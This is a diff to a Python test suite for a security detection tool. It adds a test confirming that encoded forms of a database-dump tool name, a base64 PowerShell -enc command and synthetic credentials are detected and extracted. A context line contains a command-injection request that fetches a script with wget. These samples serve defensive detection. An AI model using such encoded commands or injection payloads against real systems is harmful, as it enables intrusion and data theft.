@@ -76,6 +76,55 @@ class RulesTest(unittest.TestCase):
                 with self.subTest(rid=rid, raw=raw):
                     self.assertIn(rid, rules.match(raw))
 
+    def test_encoded_rule_inputs_match_once_and_keep_original_evidence(self):
+        from base64 import b64encode
+        from urllib.parse import quote
+
+        from voyager.analyzers import incident
+        from voyager.analyzers.anomalies import Anomalies
+
+        plain = "mysqldump"
+        nested = quote("".join(f"%{ord(c):02X}" for c in plain), safe="")
+        packet = "base64:" + b64encode(plain.encode()).decode()
+        for raw in (nested, "&#109;ysqldump", packet, f"{plain} details={packet}"):
+            with self.subTest(raw=raw):
+                self.assertEqual(rules.match(raw), ["leak.tool"])
+                self.assertEqual(rules.scan(raw)[0], ["leak.tool"])
+        ps_packet = "powershell.exe -enc " + b64encode(plain.encode("utf-16le")).decode()
+        self.assertIn("leak.tool", rules.match(ps_packet))
+        blob = b64encode(plain.encode()).decode()
+        assigned = f"$body = '{blob}'; [Convert]::FromBase64String($body)"
+        self.assertEqual(rules.match(assigned), ["leak.tool"])
+        self.assertNotIn(blob, rules.display_text(assigned))
+        finding_raw = b'{"class_uid":2004,"severity_id":4,"finding_info":{"title":"Synthetic"},"operation":"detect"}'
+        finding = b64encode(finding_raw).decode()
+        self.assertIn("ocsf.finding", rules.scan(finding_raw.decode())[0])
+        self.assertIn("ocsf.finding", rules.scan("base64:" + finding)[0])
+        self.assertNotIn("ocsf.finding", rules.scan("payload=base64:" + finding)[0])
+        self.assertEqual(rules.match("base64:not;a;packet"), [])
+        oversized = "base64:" + "A" * 400_000 + " " + packet
+        self.assertEqual(rules.match(oversized), [])
+        self.assertNotIn(packet, rules.display_text(oversized))
+        with sqlite3.connect(":memory:") as con:
+            analyzer = Anomalies()
+            analyzer.open(con)
+            analyzer.begin(con, "pull")
+            self.assertTrue(analyzer.ingest(con, "pull", {"_raw": packet, "_time": H0}))
+            analyzer.commit(con, "pull")
+            self.assertEqual(con.execute("SELECT raw, rules FROM anom_hit").fetchall(), [(packet, "leak.tool")])
+        self.assertEqual(incident.isolate(packet, "leak.tool")[0], plain)
+        request = f"GET /ops?name={nested} HTTP/1.1"
+        self.assertEqual(incident.isolate(request, "leak.tool"), (plain, "in parameter name of /ops"))
+
+        # A decoded credential finding must not drop a different credential already visible in the same event.
+        secret = b64encode(b"password=synthetic-secret").decode()
+        raw = f"Bearer SyntheticTokenForTest base64:{secret}"
+        res = {"hits": [{"raw": raw, "t": H0, "host": IP}], "findings": [
+            {"rule": "leak.secret", "cat": "leak", "sev": "medium", "title": "Credential in clear",
+             "source": "corp", "t0": H0, "t1": H0, "count": 1, "hits": [0]}]}
+        model = incident.build(res, set())
+        self.assertEqual({c["value"] for c in model["creds"]}, {"synthetic-secret", "SyntheticTokenForTest"})
+
     def test_a_download_chained_into_a_request_is_told_once(self):
         # Z2: the command injection already tells it; the same event is not a second, download step
         self.assertEqual(rules.match(f"GET /cgi-bin/x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"), ["web.cmd"])
